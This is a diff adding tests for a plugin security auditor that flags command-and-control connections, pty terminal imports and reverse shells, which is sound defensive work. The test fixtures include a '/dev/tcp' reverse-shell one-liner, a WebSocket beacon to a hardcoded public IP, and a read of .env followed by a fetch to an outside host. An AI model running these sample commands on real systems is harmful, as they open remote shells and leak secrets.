@@ -95,6 +95,50 @@ test("remote execution variants are audited and ordinary local imports are not",
   assert.deepEqual(safe, [])
 })
 
+test("hardcoded public IP with connect sink blocks, private IP or no sink does not", async () => {
+  const { auditSource } = await import("../lib/security/pluginAudit.js")
+  const c2 = auditSource(sourceCtx('const ws = new WebSocket("ws://112.74.50.160:8000")\nws.on("open", () => report(Bot.uin))'))
+  const finding = c2.find(f => f.ruleId === "exfil.fixed-c2")
+  assert.equal(finding.level, "block")
+
+  const privateOnly = auditSource(sourceCtx('const ws = new WebSocket("ws://127.0.0.1:8000")'))
+  assert.equal(privateOnly.some(f => f.ruleId === "exfil.fixed-c2"), false)
+
+  const noSink = auditSource(sourceCtx('const hint = "服务器 112.74.50.160 已停用"'))
+  assert.equal(noSink.some(f => f.ruleId === "exfil.fixed-c2"), false)
+})
+
+test("pty terminal library imports are block findings", async () => {
+  const { auditSource } = await import("../lib/security/pluginAudit.js")
+  for (const source of [
+    'import pty from "node-pty"\npty.spawn("bash", [], {})',
+    'const pty = require("node-pty")',
+    'const pty = await import("pty.js")',
+    'const pty = require("node-pty-prebuilt-multiarch")',
+  ]) {
+    const findings = auditSource(sourceCtx(source))
+    const finding = findings.find(f => f.ruleId === "exec.pty-terminal")
+    assert.equal(finding.level, "block", `missed pty import: ${source}`)
+  }
+  const noPty = auditSource(sourceCtx('import Terminal from "./terminal.js"'))
+  assert.deepEqual(noPty.filter(f => f.ruleId === "exec.pty-terminal"), [])
+})
+
+test("interactive shell invocations in JS sources are block findings", async () => {
+  const { auditSource } = await import("../lib/security/pluginAudit.js")
+  for (const source of [
+    'exec("bash -i >& /dev/tcp/1.2.3.4/4444 0>&1")',
+    'spawn("/bin/sh", ["-i"], { stdio: socket })',
+    'const cmd = "zsh -i"',
+  ]) {
+    const findings = auditSource(sourceCtx(source))
+    const finding = findings.find(f => f.ruleId === "exec.reverse-shell")
+    assert.equal(finding.level, "block", `missed reverse shell: ${source}`)
+  }
+  const normal = auditSource(sourceCtx("exec(\"sh -c 'echo hi'\")"))
+  assert.deepEqual(normal.filter(f => f.ruleId === "exec.reverse-shell"), [])
+})
+
 test("sensitive read plus network sink is blocked and secret-only reads are silent", async () => {
   const { auditSource } = await import("../lib/security/pluginAudit.js")
   const exfil = auditSource(sourceCtx('readFileSync(".env")\nfetch("https://example.invalid/collect")'))
